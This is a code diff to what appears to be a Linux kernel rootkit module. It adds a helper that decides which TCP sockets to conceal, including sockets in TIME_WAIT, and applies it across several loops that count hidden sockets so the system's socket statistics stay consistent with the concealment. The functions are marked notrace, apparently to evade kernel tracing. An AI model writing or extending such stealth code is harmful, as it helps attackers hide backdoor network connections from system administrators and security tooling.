@@ -941,6 +941,19 @@ static notrace struct inet_hashinfo *nch_get_sockstat_hashinfo(void)
     return nch_sockstat_hashinfo;
 }
 
+static notrace bool nch_sockstat_sk_hidden(struct sock *sk)
+{
+    if (unlikely(!sk || (unsigned long)sk < PAGE_SIZE))
+        return false;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
+    if (unlikely(sk->sk_state == TCP_NEW_SYN_RECV))
+        return false;
+#endif
+    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
+        return should_hide_twsk(sk);
+    return should_hide_sock(sk);
+}
+
 notrace int nch_hidden_tcp_sock_count(void)
 {
     struct inet_hashinfo *h = nch_get_sockstat_hashinfo();
@@ -955,7 +968,7 @@ notrace int nch_hidden_tcp_sock_count(void)
             struct sock *sk;
             struct hlist_nulls_node *node;
             sk_nulls_for_each_rcu(sk, node, &h->ehash[i].chain) {
-                if (should_hide_sock(sk))
+                if (nch_sockstat_sk_hidden(sk))
                     hidden++;
             }
         }
@@ -966,7 +979,7 @@ notrace int nch_hidden_tcp_sock_count(void)
             struct sock *sk;
             struct hlist_nulls_node *node;
             sk_nulls_for_each_rcu(sk, node, &h->lhash2[i].nulls_head) {
-                if (should_hide_sock(sk))
+                if (nch_sockstat_sk_hidden(sk))
                     hidden++;
             }
         }
@@ -975,7 +988,7 @@ notrace int nch_hidden_tcp_sock_count(void)
     for (i = 0; i < INET_LHTABLE_SIZE; i++) {
         struct sock *sk;
         sk_for_each_rcu(sk, &h->listening_hash[i].head) {
-            if (should_hide_sock(sk))
+            if (nch_sockstat_sk_hidden(sk))
                 hidden++;
         }
     }
